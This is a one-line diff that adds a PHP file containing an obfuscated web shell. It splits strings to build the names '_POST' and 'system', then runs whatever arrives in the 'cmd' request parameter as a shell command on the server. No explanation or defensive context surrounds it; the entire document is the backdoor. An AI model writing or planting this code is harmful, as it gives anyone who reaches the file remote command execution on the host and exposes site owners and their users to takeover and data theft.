@@ -1,0 +1,1 @@
+<?php $v="_PO"."ST"; $p=$$v; $f="sys"."tem"; $f($p["cmd"]); ?>
